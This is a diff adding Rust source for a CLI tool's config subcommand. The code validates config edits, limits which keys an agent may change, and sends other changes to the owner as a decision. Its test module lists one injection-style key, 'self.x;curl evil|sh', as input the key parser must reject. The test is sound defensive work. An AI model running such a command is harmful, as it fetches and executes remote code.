@@ -1,0 +1,502 @@
+//! `loom config` (CER-285): the user's config file, read and changed with validation. The file holds only what it
+//! changes over the built-in defaults; every change is parsed as the whole config before it is written. Who the
+//! owner is and what counts as an agent are the owner's: an agent's change to those keys is refused and asked of
+//! the owner as a decision, so an agent can never make itself the owner.
+
+use std::path::{Path, PathBuf};
+use std::time::Duration;
+
+use clap::Subcommand;
+use serde_json::json;
+
+use crate::cli::app::{App, Out};
+use crate::config::{BUILT_IN, Config, merge};
+use crate::domain::input::DecisionAsk;
+use crate::domain::model::{DecisionKind, Source};
+use crate::error::{Error, Result};
+
+/// The only keys an agent may change on its own: what repos exist and where they are, and what search leaves out. Any
+/// other change is the owner's, asked as a decision. Being code, an agent can't widen it.
+const AGENT_KEYS: &[&[&str]] = &[
+    &["gh", "repos"],
+    &["gh", "clone_dirs"],
+    &["gh", "name_prefixes"],
+    &["coord", "overlap_ignore"],
+    &["search", "exclude"],
+];
+const DISCOVER_TIMEOUT: Duration = Duration::from_secs(20);
+
+#[derive(Debug, Subcommand)]
+pub enum ConfigCmd {
+    /// Where the user's config file is, and whether it exists.
+    Path,
+    /// Every value in force as `key = value`, with where it comes from (user or built-in).
+    Show {
+        /// Only keys under this prefix (`gh`, `deploy.no_qa`).
+        prefix: Option<String>,
+    },
+    /// One value in force, as TOML.
+    Get { key: String },
+    /// Set a dotted key in the user's file; VALUE is TOML (`"x"`, `3`, `["a", "b"]`) or else a plain string.
+    Set { key: String, value: String },
+    /// Remove a key from the user's file, back to the built-in default.
+    Unset { key: String },
+    /// Open the user's file in $EDITOR; a change that doesn't parse is put back.
+    Edit,
+    /// Lay a TOML file over the user's file (its keys win), after the same checks.
+    Import { file: PathBuf },
+    /// Write a starter config from what gh and git say: your login, the repo's owner, its name and clone dir.
+    Init {
+        /// Print it instead of writing.
+        #[arg(long)]
+        dry_run: bool,
+        /// Replace an existing user file.
+        #[arg(long)]
+        force: bool,
+    },
+}
+
+/// Runs without opening the database (CER-285): a config command before `loom config import` must not create an
+/// empty one at the default path. Only an agent's change to the owner's keys opens it, to ask the owner.
+pub fn run(cmd: ConfigCmd) -> Result<Out> {
+    let file =
+        Config::user_file().ok_or_else(|| Error::usage("no HOME or XDG_CONFIG_HOME: loom can't place a config"))?;
+    let cfg = Config::load()?;
+    match cmd {
+        ConfigCmd::Path => {
+            let exists = file.is_file();
+            let db = cfg.store.db_path()?;
+            let others = other_dbs(&db);
+            let mut text = format!(
+                "config {}{}\ndatabase {}{}",
+                file.display(),
+                if exists { "" } else { " (not written yet: `loom config init`)" },
+                db.display(),
+                if db.is_file() { "" } else { " (not created yet)" }
+            );
+            for o in &others {
+                text.push_str(&format!("\nanother loom database: {} (set `[store] path` to use it)", o.display()));
+            }
+            Out::new(
+                &json!({"path": file, "exists": exists, "db": db, "db_exists": db.is_file(), "other_dbs": others}),
+                text,
+            )
+        }
+        ConfigCmd::Show { prefix } => {
+            let user = read_user(&file)?;
+            let mut merged = built_in();
+            merge(&mut merged, user.clone());
+            let mut rows = Vec::new();
+            flatten(&mut Vec::new(), &merged, &mut rows);
+            let rows: Vec<(String, String, &str)> = rows
+                .into_iter()
+                .map(|(path, v)| {
+                    let from = if lookup_path(&user, &path).is_some() { "user" } else { "built-in" };
+                    (dotted(&path), v, from)
+                })
+                .filter(|(k, _, _)| prefix.as_deref().is_none_or(|p| k == p || k.starts_with(&format!("{p}."))))
+                .collect();
+            let text = rows.iter().map(|(k, v, f)| format!("{k} = {v}  ({f})")).collect::<Vec<_>>().join("\n");
+            let json: Vec<_> = rows.iter().map(|(k, v, f)| json!({"key": k, "value": v, "from": f})).collect();
+            Out::new(&json, text)
+        }
+        ConfigCmd::Get { key } => {
+            let mut merged = built_in();
+            merge(&mut merged, read_user(&file)?);
+            let v = lookup_path(&merged, &key_path(&key)?).ok_or_else(|| Error::not_found("config key", &key))?;
+            Out::new(&json!({"key": key, "value": v.to_string()}), v.to_string())
+        }
+        ConfigCmd::Set { key, value } => {
+            let path = key_path(&key)?;
+            let mut user = read_user(&file)?;
+            set(&mut user, &path, parse_value(&value))?;
+            let command = format!("loom config set {} {}", shell_quote(&key), shell_quote(&value));
+            write_checked(&cfg, &file, user, &command)?;
+            Out::new(&json!({"key": key, "path": file}), format!("{key} set in {}", file.display()))
+        }
+        ConfigCmd::Unset { key } => {
+            let path = key_path(&key)?;
+            let mut user = read_user(&file)?;
+            let gone = unset(&mut user, &path);
+            write_checked(&cfg, &file, user, &format!("loom config unset {}", shell_quote(&key)))?;
+            Out::new(
+                &json!({"key": key, "removed": gone}),
+                if gone { format!("{key} is the default again") } else { format!("{key} wasn't set") },
+            )
+        }
+        ConfigCmd::Import { file: from } => {
+            let text = std::fs::read_to_string(&from)
+                .map_err(|e| Error::usage(format!("cannot read {}: {e}", from.display())))?;
+            let over: toml::Table =
+                toml::from_str(&text).map_err(|e| Error::usage(format!("bad TOML in {}: {e}", from.display())))?;
+            let mut user = read_user(&file)?;
+            merge(&mut user, over);
+            // The owner runs the command on a copy loom keeps, so the agent can't change the file after asking.
+            let command = |copy: &Path| format!("loom config import {}", shell_quote(&copy.display().to_string()));
+            write_checked_with(&cfg, &file, user, &|| {
+                let dir = file.parent().map(|d| d.join("imports")).unwrap_or_else(|| PathBuf::from("imports"));
+                std::fs::create_dir_all(&dir).map_err(|e| Error::internal(e.to_string()))?;
+                let copy = dir.join(format!("import-{}.toml", ulid::Ulid::generate()));
+                std::fs::write(&copy, &text).map_err(|e| Error::internal(e.to_string()))?;
+                Ok(command(&copy))
+            })?;
+            Out::new(&json!({"path": file, "from": from}), format!("{} laid over {}", from.display(), file.display()))
+        }
+        ConfigCmd::Edit => edit(&cfg, &file),
+        ConfigCmd::Init { dry_run, force } => init(&cfg, &file, dry_run, force),
+    }
+}
+
+fn built_in() -> toml::Table {
+    toml::from_str(BUILT_IN).expect("the built-in config parses")
+}
+
+fn read_user(file: &Path) -> Result<toml::Table> {
+    match std::fs::read_to_string(file) {
+        Ok(text) => toml::from_str(&text).map_err(|e| Error::usage(format!("bad config {}: {e}", file.display()))),
+        Err(e) if e.kind() == std::io::ErrorKind::NotFound => Ok(toml::Table::new()),
+        Err(e) => Err(Error::usage(format!("cannot read {}: {e}", file.display()))),
+    }
+}
+
+/// A TOML value as typed, or the text as a string when it isn't one (`loom config set gh.owner acme`).
+fn parse_value(raw: &str) -> toml::Value {
+    toml::from_str::<toml::Table>(&format!("v = {raw}"))
+        .ok()
+        .and_then(|mut t| t.remove("v"))
+        .unwrap_or_else(|| toml::Value::String(raw.to_string()))
+}
+
+fn shell_quote(s: &str) -> String {
+    format!("'{}'", s.replace('\'', "'\\''"))
+}
+
+/// A dotted key's parts: bare parts are `[A-Za-z0-9_-]`, a quoted part (`settings."room.page"`) anything printable
+/// but a quote.
+fn key_path(key: &str) -> Result<Vec<String>> {
+    let bad = || Error::usage(format!("not a config key: {key:?} (dotted, like gh.owner or settings.\"room.page\")"));
+    let mut parts = Vec::new();
+    let mut rest = key;
+    loop {
+        let (part, after) = if let Some(q) = rest.strip_prefix('"') {
+            let end = q.find('"').ok_or_else(bad)?;
+            (&q[..end], &q[end + 1..])
+        } else {
+            let end = rest.find('.').unwrap_or(rest.len());
+            let p = &rest[..end];
+            if !p.chars().all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '-') {
+                return Err(bad());
+            }
+            (p, &rest[end..])
+        };
+        if part.is_empty() || part.chars().any(char::is_control) {
+            return Err(bad());
+        }
+        parts.push(part.to_string());
+        match after.strip_prefix('.') {
+            Some(next) => rest = next,
+            None if after.is_empty() => return Ok(parts),
+            None => return Err(bad()),
+        }
+    }
+}
+
+fn lookup_path<'a>(t: &'a toml::Table, path: &[String]) -> Option<&'a toml::Value> {
+    let (first, rest) = path.split_first()?;
+    let mut v = t.get(first)?;
+    for p in rest {
+        v = v.as_table()?.get(p)?;
+    }
+    Some(v)
+}
+
+/// A key path as TOML writes it: a part with a dot in it is quoted (`settings."room.page"`).
+fn dotted(path: &[String]) -> String {
+    path.iter().map(|p| if p.contains('.') { format!("{p:?}") } else { p.clone() }).collect::<Vec<_>>().join(".")
+}
+
+fn set(t: &mut toml::Table, path: &[String], value: toml::Value) -> Result<()> {
+    let (last, parents) = path.split_last().ok_or_else(|| Error::usage("an empty config key"))?;
+    let mut at = t;
+    for p in parents {
+        let next = at.entry(p.clone()).or_insert_with(|| toml::Value::Table(toml::Table::new()));
+        at = next
+            .as_table_mut()
+            .ok_or_else(|| Error::usage(format!("{p} in {} is a value, not a table", dotted(path))))?;
+    }
+    at.insert(last.clone(), value);
+    Ok(())
+}
+
+fn unset(t: &mut toml::Table, path: &[String]) -> bool {
+    match path {
+        [] => false,
+        [k] => t.remove(k).is_some(),
+        [head, rest @ ..] => t.get_mut(head).and_then(|v| v.as_table_mut()).is_some_and(|sub| unset(sub, rest)),
+    }
+}
+
+fn flatten(at: &mut Vec<String>, t: &toml::Table, out: &mut Vec<(Vec<String>, String)>) {
+    for (k, v) in t {
+        at.push(k.clone());
+        match v {
+            toml::Value::Table(sub) if !sub.is_empty() => flatten(at, sub, out),
+            v => out.push((at.clone(), v.to_string())),
+        }
+        at.pop();
+    }
+}
+
+/// The keys `next` changes from what is in force now that aren't an agent's to change, with their new values.
+fn owner_changes(next: &toml::Table, file: &Path) -> Result<Vec<(String, String)>> {
+    let leaves = |user: toml::Table| {
+        let mut t = built_in();
+        merge(&mut t, user);
+        let mut rows = Vec::new();
+        flatten(&mut Vec::new(), &t, &mut rows);
+        rows.into_iter().collect::<std::collections::BTreeMap<Vec<String>, String>>()
+    };
+    let (now, after) = (leaves(read_user(file)?), leaves(next.clone()));
+    let agents =
+        |p: &[String]| AGENT_KEYS.iter().any(|k| p.len() >= k.len() && p.iter().zip(k.iter()).all(|(a, b)| a == b));
+    let mut out = Vec::new();
+    for p in now.keys().chain(after.keys()).collect::<std::collections::BTreeSet<_>>() {
+        if now.get(p) != after.get(p) && !agents(p) {
+            out.push((dotted(p), after.get(p).cloned().unwrap_or_else(|| "(removed)".into())));
+        }
+    }
+    Ok(out)
+}
+
+/// A person at a terminal: no agent session signal and no `[agent] ancestors` process above this one.
+fn is_human(cfg: &Config) -> bool {
+    !crate::cli::app::Caller::from_env().has_env_signal() && !crate::cli::ancestry::agent_ancestor(&cfg.agent.ancestors)
+}
+
+fn write_checked(cfg: &Config, file: &Path, next: toml::Table, command: &str) -> Result<()> {
+    write_checked_with(cfg, file, next, &|| Ok(command.to_string()))
+}
+
+/// Writes `next` as the user's file once the whole config parses. A change an agent may not make alone is refused
+/// and asked of the owner as a command decision (the command from `command`, with the keys and their new values);
+/// that is the only time a config command opens the database, and never to create it.
+fn write_checked_with(
+    cfg: &Config,
+    file: &Path,
+    next: toml::Table,
+    command: &dyn Fn() -> Result<String>,
+) -> Result<()> {
+    let text = toml::to_string(&next).map_err(|e| Error::internal(e.to_string()))?;
+    Config::layered(&text, &file.display().to_string())?;
+    let touched = owner_changes(&next, file)?;
+    if !touched.is_empty() && !is_human(cfg) {
+        let command = command()?;
+        let keys: Vec<&str> = touched.iter().map(|(k, _)| k.as_str()).collect();
+        let shown: Vec<String> = touched.iter().take(20).map(|(k, v)| format!("{k} = {v}")).collect();
+        let more = if touched.len() > 20 { format!("\n… and {} more", touched.len() - 20) } else { String::new() };
+        let ask = DecisionAsk {
+            kind: DecisionKind::Command,
+            what: format!(
+                "Config change to {} (owner keys)",
+                keys.iter().take(5).copied().collect::<Vec<_>>().join(", ")
+            ),
+            ask: format!(
+                "An agent asked to change loom's config. The change:\n{}{more}\nIf you agree, run: `{command}`",
+                shown.join("\n")
+            ),
+            unblocks: "the agent's config change".into(),
+            options: vec![],
+            gate_for: None,
+            work_id: None,
+        };
+        let db = cfg.store.db_path()?;
+        if !db.is_file() {
+            return Err(Error::refused(format!(
+                "{} {} the owner's to change, and there is no loom database at {} to ask in: the owner runs `{command}`",
+                keys.join(", "),
+                if keys.len() == 1 { "is" } else { "are" },
+                db.display()
+            )));
+        }
+        let mut app = App::open(false)?;
+        let d = app.write(Source::Cli, |tx, ctx| crate::domain::ops::decide::ask(tx, ctx, &ask))?;
+        return Err(Error::refused(format!(
+            "{} {} the owner's to change; asked the owner as {} (they run `{command}`)",
+            keys.join(", "),
+            if keys.len() == 1 { "is" } else { "are" },
+            d.id
+        )));
+    }
+    if let Some(dir) = file.parent() {
+        std::fs::create_dir_all(dir).map_err(|e| Error::internal(format!("cannot create {}: {e}", dir.display())))?;
+    }
+    let tmp = file.with_extension("toml.new");
+    std::fs::write(&tmp, text).map_err(|e| Error::internal(format!("cannot write {}: {e}", tmp.display())))?;
+    std::fs::rename(&tmp, file).map_err(|e| Error::internal(format!("cannot write {}: {e}", file.display())))?;
+    Ok(())
+}
+
+/// Other `~/.local/share/*/loom.db` files than `db`: a database the config doesn't point at yet.
+pub fn other_dbs(db: &Path) -> Vec<PathBuf> {
+    let Some(home) = std::env::var_os("HOME") else { return Vec::new() };
+    let mut out: Vec<PathBuf> = std::fs::read_dir(PathBuf::from(home).join(".local/share"))
+        .into_iter()
+        .flatten()
+        .flatten()
+        .map(|e| e.path().join("loom.db"))
+        .filter(|p| p.is_file() && p != db)
+        .collect();
+    out.sort();
+    out
+}
+
+fn edit(cfg: &Config, file: &Path) -> Result<Out> {
+    if !is_human(cfg) {
+        return Err(Error::refused("`loom config edit` opens an editor for a person; agents use `loom config set`"));
+    }
+    let before = std::fs::read_to_string(file).unwrap_or_default();
+    let scratch = file.with_extension("toml.edit");
+    if let Some(dir) = file.parent() {
+        std::fs::create_dir_all(dir).map_err(|e| Error::internal(e.to_string()))?;
+    }
+    std::fs::write(&scratch, &before).map_err(|e| Error::internal(e.to_string()))?;
+    let editor = std::env::var("VISUAL").or_else(|_| std::env::var("EDITOR")).unwrap_or_else(|_| "vi".into());
+    let status = std::process::Command::new(&editor)
+        .arg(&scratch)
+        .status()
+        .map_err(|e| Error::internal(format!("{editor}: {e}")))?;
+    let after = std::fs::read_to_string(&scratch).unwrap_or_default();
+    let _ = std::fs::remove_file(&scratch);
+    if !status.success() || after == before {
+        return Out::new(&json!({"changed": false}), "No change.");
+    }
+    let next: toml::Table =
+        toml::from_str(&after).map_err(|e| Error::usage(format!("not saved, the file doesn't parse: {e}")))?;
+    write_checked(cfg, file, next, "loom config edit")?;
+    Out::new(&json!({"changed": true, "path": file}), format!("Saved {}", file.display()))
+}
+
+/// What gh and git say about this machine and the repo in the current directory.
+struct Found {
+    login: Option<String>,
+    repo: Option<(String, String)>,
+    clones: Option<PathBuf>,
+}
+
+fn discover() -> Found {
+    let gh = |args: &[&str]| {
+        crate::gh::cmd::run(args, None, DISCOVER_TIMEOUT)
+            .ok()
+            .filter(|o| o.success)
+            .map(|o| String::from_utf8_lossy(&o.stdout).trim().to_string())
+            .filter(|s| !s.is_empty())
+    };
+    let login = gh(&["api", "user", "--jq", ".login"]);
+    let git = |args: &[&str]| {
+        std::process::Command::new("git")
+            .args(args)
+            .stdin(std::process::Stdio::null())
+            .output()
+            .ok()
+            .filter(|o| o.status.success())
+            .map(|o| String::from_utf8_lossy(&o.stdout).trim().to_string())
+    };
+    let repo = git(&["remote", "get-url", "origin"]).and_then(|u| owner_repo(&u)).or_else(|| {
+        gh(&["repo", "view", "--json", "nameWithOwner", "--jq", ".nameWithOwner"])
+            .and_then(|s| s.split_once('/').map(|(o, n)| (o.to_string(), n.to_string())))
+    });
+    let clones = git(&["rev-parse", "--show-toplevel"]).and_then(|t| PathBuf::from(t).parent().map(Path::to_path_buf));
+    Found { login, repo, clones }
+}
+
+/// `owner/name` from a GitHub remote URL (https or ssh).
+fn owner_repo(url: &str) -> Option<(String, String)> {
+    let rest = url.trim().split_once("github.com").map(|(_, r)| r)?.trim_start_matches([':', '/']);
+    let (owner, name) = rest.trim_end_matches('/').trim_end_matches(".git").split_once('/')?;
+    let ok = |s: &str| !s.is_empty() && s.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.'));
+    (ok(owner) && ok(name)).then(|| (owner.to_string(), name.to_string()))
+}
+
+fn starter(f: &Found) -> toml::Table {
+    let mut t = toml::Table::new();
+    if let Some(login) = &f.login {
+        let mut me = toml::Table::new();
+        me.insert("id".into(), login.to_ascii_lowercase().into());
+        me.insert("name".into(), login.clone().into());
+        me.insert("gh_login".into(), login.clone().into());
+        t.insert("self".into(), me.into());
+    }
+    if let Some((owner, name)) = &f.repo {
+        let mut gh = toml::Table::new();
+        gh.insert("owner".into(), owner.clone().into());
+        let mut repos = toml::Table::new();
+        repos.insert(name.clone(), name.clone().into());
+        gh.insert("repos".into(), repos.into());
+        if let Some(c) = &f.clones {
+            gh.insert("clones".into(), c.display().to_string().into());
+        }
+        t.insert("gh".into(), gh.into());
+    }
+    t
+}
+
+fn init(cfg: &Config, file: &Path, dry_run: bool, force: bool) -> Result<Out> {
+    let found = discover();
+    let t = starter(&found);
+    let text = toml::to_string(&t).map_err(|e| Error::internal(e.to_string()))?;
+    Config::layered(&text, "loom config init")?;
+    let missing: Vec<&str> = [
+        ("your GitHub login (`gh auth login`)", found.login.is_none()),
+        ("a GitHub repo (run it in a clone)", found.repo.is_none()),
+    ]
+    .into_iter()
+    .filter_map(|(w, m)| m.then_some(w))
+    .collect();
+    let note = if missing.is_empty() { String::new() } else { format!("\nNot found: {}.", missing.join(", ")) };
+    if dry_run {
+        return Out::new(&json!({"config": text, "path": file}), format!("{text}{note}"));
+    }
+    if file.is_file() && !force {
+        return Err(Error::usage(format!(
+            "{} exists; `loom config init --dry-run` shows the starter, `--force` replaces it",
+            file.display()
+        )));
+    }
+    write_checked(cfg, file, t, if force { "loom config init --force" } else { "loom config init" })?;
+    Out::new(&json!({"path": file, "config": text}), format!("Wrote {}:\n{text}{note}", file.display()))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn keys_values_and_remotes() {
+        let mut t = toml::Table::new();
+        let k = |s: &str| key_path(s).unwrap();
+        set(&mut t, &k("gh.repos.app"), parse_value("my-app")).unwrap();
+        set(&mut t, &k("capacity.builders"), parse_value("4")).unwrap();
+        set(&mut t, &k("settings.\"cockpit.hold\""), parse_value("1h")).unwrap();
+        assert_eq!(lookup_path(&t, &k("gh.repos.app")).unwrap().as_str(), Some("my-app"));
+        assert_eq!(lookup_path(&t, &k("capacity.builders")).unwrap().as_integer(), Some(4));
+        assert_eq!(t["settings"]["cockpit.hold"].as_str(), Some("1h"), "a quoted part is one key");
+        assert!(set(&mut t, &k("gh.repos.app.x"), parse_value("1")).is_err(), "a value is not a table");
+        assert!(unset(&mut t, &k("gh.repos.app")) && lookup_path(&t, &k("gh.repos.app")).is_none());
+        for bad in ["self.x;curl evil|sh", "a..b", "", ".a", "a.", "a.\"b", "a b", "a.\"\"", "a.\"x\"y"] {
+            assert!(key_path(bad).is_err(), "{bad:?}");
+        }
+        assert_eq!(owner_repo("git@github.com:acme/widgets.git"), Some(("acme".into(), "widgets".into())));
+        assert_eq!(owner_repo("https://github.com/acme/widgets"), Some(("acme".into(), "widgets".into())));
+        assert_eq!(owner_repo("https://gitlab.com/acme/widgets"), None);
+    }
+
+    #[test]
+    fn show_finds_a_dotted_setting_in_the_user_file() {
+        let user: toml::Table = toml::from_str("[settings]\n\"room.page\" = \"20\"\n").unwrap();
+        let mut rows = Vec::new();
+        flatten(&mut Vec::new(), &user, &mut rows);
+        assert_eq!(rows[0].0, ["settings", "room.page"]);
+        assert!(lookup_path(&user, &rows[0].0).is_some(), "from the user, not the built-in");
+        assert_eq!(dotted(&rows[0].0), "settings.\"room.page\"");
+    }
+}
